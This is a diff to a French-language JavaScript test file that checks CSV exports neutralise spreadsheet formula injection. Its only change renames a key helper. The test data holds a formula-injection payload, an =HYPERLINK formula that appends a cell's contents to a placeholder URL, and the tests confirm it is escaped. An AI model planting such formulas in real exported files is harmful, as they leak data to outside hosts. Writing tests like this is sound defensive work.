@@ -29,7 +29,7 @@ const lireBlob = (E, b) => new Promise((res, rej) => { const r = new E.w.FileRea
   verifier(f1 && f1.nom === 'Essai.csv' && t1 === '﻿"Nom";"Montant"\r\n"\'=1+1";"-12,50"\r\n"\'+33 6 00 00 00 00";"-3"', 'telechargerCSV : cellules neutralisées dans le fichier', JSON.stringify(t1));
   const dossier = J('S.eleves.find(e => estInscrit(e))[COL.dossier]');
   I(`window.__T = { id: 99999, nom: 'Essai: tableau', cible: 'eleves', eleves: [${JSON.stringify(dossier)}], classes: [], regimes: [], sources: [], colonnes: [{ id: 'c1', nom: '=1+1', type: 'texte' }, { id: 'c2', nom: 'Montant', type: 'texte' }] };
-    S.valeurs.set(cle(99999, ${JSON.stringify(dossier)}, 'c1'), { valeur: '=HYPERLINK("https://exemple.invalid/?"&A1,"clic")' }); S.valeurs.set(cle(99999, ${JSON.stringify(dossier)}, 'c2'), { valeur: '-12,50' });`);
+    S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c1'), { valeur: '=HYPERLINK("https://exemple.invalid/?"&A1,"clic")' }); S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c2'), { valeur: '-12,50' });`);
   n = A.fichiers.length; I('exporterCSV(window.__T)'); await sleep(100);
   const f2 = A.fichiers.slice(n).find(f => f.type === 'csv'), t2 = f2 ? await lireBlob(A, f2.blob) : '';
   verifier(f2 && f2.nom === 'Essai_ tableau.csv' && t2.startsWith('﻿"\'=1+1";"Montant"\r\n"\'=HYPERLINK(""https://exemple.invalid/?""&A1,""clic"")";"-12,50"'), 'exporterCSV (tableau de travail) : en-tête et valeur neutralisés, montant intact, nom de fichier nettoyé', JSON.stringify(t2).slice(0, 300));
